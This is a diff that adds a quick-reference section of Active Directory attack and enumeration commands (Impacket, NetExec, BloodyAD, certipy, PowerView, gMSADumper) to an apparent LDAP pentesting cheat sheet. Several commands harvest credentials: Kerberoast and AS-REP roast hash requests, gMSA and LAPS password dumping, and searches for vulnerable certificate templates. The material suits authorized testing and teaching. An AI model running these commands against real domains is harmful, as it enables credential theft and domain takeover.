@@ -220,3 +220,41 @@ ldapsearch -H ldap://<DC_IP> -D '<USERNAME>@<DOMAIN>' -w '<PASSWORD>' \
 | `1.2.840.113556.1.4.803` | `LDAP_MATCHING_RULE_BIT_AND` | Match if ALL specified bits are set |
 | `1.2.840.113556.1.4.804` | `LDAP_MATCHING_RULE_BIT_OR` | Match if ANY specified bit is set |
 | `1.2.840.113556.1.4.1941` | `LDAP_MATCHING_RULE_IN_CHAIN` | Recursive group membership traversal |
+
+---
+
+## 7. Tool-Specific Quick Reference
+
+```bash
+# Impacket
+impacket-findDelegation '<DOMAIN>/<USERNAME>:<PASSWORD>' -dc-ip <DC_IP>
+impacket-GetUserSPNs '<DOMAIN>/<USERNAME>:<PASSWORD>' -dc-ip <DC_IP> -request -outputfile <KERBEROAST_OUTPUT>
+impacket-GetNPUsers '<DOMAIN>/<USERNAME>:<PASSWORD>' -dc-ip <DC_IP> -request -format hashcat -outputfile <ASREP_OUTPUT>
+impacket-dacledit -action read -target '<TARGET_USER>' -dc-ip <DC_IP> '<DOMAIN>/<USERNAME>:<PASSWORD>'
+
+# NetExec (nxc)
+nxc ldap <DC_IP> -u '<USERNAME>' -p '<PASSWORD>' --users --groups --computers
+nxc ldap <DC_IP> -u '<USERNAME>' -p '<PASSWORD>' --gmsa --trusted-for-delegation --password-not-required
+nxc ldap <DC_IP> -u '<USERNAME>' -p '<PASSWORD>' -M laps -M adcs -M maq -M ldap-checker
+
+# BloodyAD
+bloodyAD -u '<USERNAME>' -p '<PASSWORD>' -d '<DOMAIN>' --host <DC_IP> get object '<TARGET_USER>' --attr nTSecurityDescriptor
+bloodyAD -u '<USERNAME>' -p '<PASSWORD>' -d '<DOMAIN>' --host <DC_IP> get search --filter '(LDAP_FILTER)' --attr attr1,attr2
+
+# windapsearch / ldapdomaindump / gMSADumper / certipy
+windapsearch -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' --dc <DC_IP> -m privileged-users
+ldapdomaindump -u '<DOMAIN>\<USERNAME>' -p '<PASSWORD>' <DC_IP> -o /tmp/lddump/
+gMSADumper.py -u '<USERNAME>' -p '<PASSWORD>' -d '<DOMAIN>' -l <DC_IP>
+certipy find -u '<USERNAME>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DC_IP> -vulnerable -stdout
+```
+
+```powershell
+# PowerView
+Get-DomainUser -SPN
+Get-DomainComputer -Unconstrained
+Get-DomainComputer -TrustedToAuth
+Get-DomainObjectAcl -Identity '<TARGET_USER>' -ResolveGUIDs
+Find-InterestingDomainAcl -ResolveGUIDs
+Get-DomainGPO
+Get-DomainTrust
+```
